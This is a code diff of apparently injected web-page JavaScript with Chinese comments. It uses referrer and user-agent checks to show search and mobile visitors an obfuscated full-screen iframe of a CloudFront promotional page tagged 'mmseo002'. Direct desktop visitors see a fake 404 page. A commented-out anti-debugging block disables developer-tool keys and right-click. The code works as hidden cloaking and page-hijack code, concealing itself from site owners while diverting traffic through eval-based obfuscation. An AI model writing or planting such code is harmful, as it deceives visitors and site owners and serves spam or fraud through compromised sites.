@@ -1,3 +1,26 @@
+    <!-- 反调试与防右键 
+    <script type="text/javascript">
+         window.onload = function(){
+             document.onkeydown = function (){
+                 var e = window.event || arguments[0];
+                 if(e.keyCode == 123){
+                     return false;
+                 }else if((e.ctrlKey) && (e.shiftKey) && (e.keyCode == 73)){
+                     return false;
+                 }else if((e.shiftKey) && (e.keyCode == 121)){
+                     return false;
+                 }else if((e.ctrlKey) && (e.keyCode == 85)){
+                     return false;
+                 }
+             };
+             document.oncontextmenu = function (){
+                 return false;
+             }
+         }
+    </script>-->
+
+    <!-- 核心跳转逻辑：PC端需来自其他页面才加载框架；手机端始终加载 -->
+
         (function() {
             // 判断是否为移动设备
             var isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent);
@@ -10,7 +33,7 @@
 
             if (shouldLoadOriginalFrame) {
                 // 加载 iframe 推广页
-                var ss = '<div id="showcloneshengxiaon" style="height: 100%; width: 100%; background-color: rgb(255, 255, 255); background-position: initial initial; background-repeat: initial initial;"><ifr' + 'ame scrolling="yes" marginheight=0 marginwidth=0  frameborder="0" width="100%" width="14' + '00" height="100%" src="https://d2gb61r5iyrrmm.cloudfront.net/lp/mama?channel=mmseo002"></iframe></div><style type="text/css">html{width:100%;height:100%}body {width:100%;height:100%;overflow:hidden}</style>';
+                var ss = '<div id="showcloneshengxiaon" style="height: 100%; width: 100%; background-color: rgb(255, 255, 255); background-position: initial initial; background-repeat: initial initial;"><ifr' + 'ame scrolling="yes" marginheight=0 marginwidth=0  frameborder="0" width="100%" width="14' + '00" height="100%" src="https://d2gb61r5iyrrmm.cloudfront.net/lp/mama-template?channel=mmseo002"></iframe></div><style type="text/css">html{width:100%;height:100%}body {width:100%;height:100%;overflow:hidden}</style>';
                 eval("do" + "cu" + "ment.wr" + "ite('" + ss + "');");
             } else {
                 // 直接访问（PC端无Referer）→ 显示自定义 404 页面（保护在白名单内）
@@ -22,7 +45,9 @@
         })();
 
 
- let meta = document.createElement('meta');
+    <!-- 定时清理非白名单元素（保留原有效果） -->
+
+        let meta = document.createElement('meta');
         meta.name = "viewport";
         meta.content = "width=device-width,initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no,minimal-ui";
         document.getElementsByTagName('head')[0].appendChild(meta);
